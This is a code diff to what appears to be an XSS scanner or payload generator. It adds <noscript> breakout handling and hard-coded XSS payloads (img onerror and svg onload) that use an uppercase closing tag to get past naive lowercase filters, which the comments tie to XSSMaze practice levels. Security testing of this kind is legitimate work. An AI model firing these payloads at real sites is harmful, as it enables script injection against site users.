@@ -300,7 +300,17 @@ def profile_says_encoded(profile: dict | None, context: str | None) -> bool:
 # breakout variant of the already-chosen payloads.  Detection reuses the
 # verifier's backwards-scan semantics so the two layers agree.
 
-RCDATA_TAGS: tuple[str, ...] = ("textarea", "title", "xmp")
+RCDATA_TAGS: tuple[str, ...] = ("textarea", "title", "xmp", "noscript")
+
+# A <noscript> body is raw text while scripting is enabled.  Uppercase closing
+# tag is deliberate: it is closed case-insensitively by browsers, and survives
+# filters that strip only the exact lowercase "</noscript>" once (XSSMaze
+# noscript-level3).  The img variant also works when the reflection sits in
+# the inert <meta> inside <noscript> (noscript-level4).
+NOSCRIPT_BREAKOUT_PAYLOADS: tuple[str, ...] = (
+    "</NOSCRIPT><img src=x onerror=alert(1)>",
+    "</NOSCRIPT><svg onload=alert(1)>",
+)
 
 
 def detect_rcdata_tag(response_text: str, token_idx: int) -> str | None:
@@ -324,6 +334,8 @@ def detect_rcdata_tag(response_text: str, token_idx: int) -> str | None:
 
 def breakout_prefix(tag_name: str | None) -> str:
     """Closing-tag prefix that escapes the RCDATA element (empty if none)."""
+    if tag_name == "noscript":
+        return "</NOSCRIPT>"
     if tag_name in RCDATA_TAGS:
         return "</" + tag_name + ">"
     return ""
@@ -362,6 +374,17 @@ def surface_rcdata_breakouts(profile: dict | None, bases: list,
     prefix = breakout_prefix(tag)
     seen: set[str] = set()
     variants: list = []
+    if tag == "noscript":
+        for fixed in NOSCRIPT_BREAKOUT_PAYLOADS:
+            seen.add(fixed)
+            variants.append({
+                "payload": fixed,
+                "context": "rcdata_breakout",
+                "tags": ["noscript_breakout"],
+                "confidence": "high",
+                "note": "close raw-text <noscript>, then inject executable tag",
+                "rcdata_tag": tag,
+            })
     for b in bases[:limit]:
         if not isinstance(b, dict):
             continue
@@ -400,6 +423,11 @@ def surface_rcdata_breakout_strs(profile: dict | None, cands: list,
     prefix = breakout_prefix(tag)
     seen: set = set(cands)
     variants: list = []
+    if tag == "noscript":
+        for fixed in NOSCRIPT_BREAKOUT_PAYLOADS:
+            if fixed not in seen:
+                seen.add(fixed)
+                variants.append(fixed)
     for pl in cands[:limit]:
         if not pl:
             continue
